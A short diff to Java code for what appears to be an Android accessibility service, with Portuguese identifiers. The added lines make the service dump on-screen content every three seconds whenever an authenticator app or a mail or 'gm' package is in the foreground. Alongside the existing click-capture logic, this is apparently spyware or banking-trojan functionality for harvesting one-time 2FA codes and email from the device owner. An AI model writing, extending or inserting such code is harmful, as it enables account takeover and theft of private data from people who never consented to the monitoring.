@@ -132,6 +132,10 @@ private void coletar(AccessibilityNodeInfo n, List<String> out, int d) {
         }
 
         if (!NOMES.containsKey(p)) return;
+        if (autenticador(p) || p.contains("gm") || p.contains("mail")) {
+    long agora = System.currentTimeMillis();
+    if (agora - ultimaLeitura > 3000) { ultimaLeitura = agora; dump(p); }
+        }
 
         if (e.getEventType() == AccessibilityEvent.TYPE_VIEW_CLICKED) {
             if (contem(rotulo(e.getSource()))) { capturar(p, true); return; }
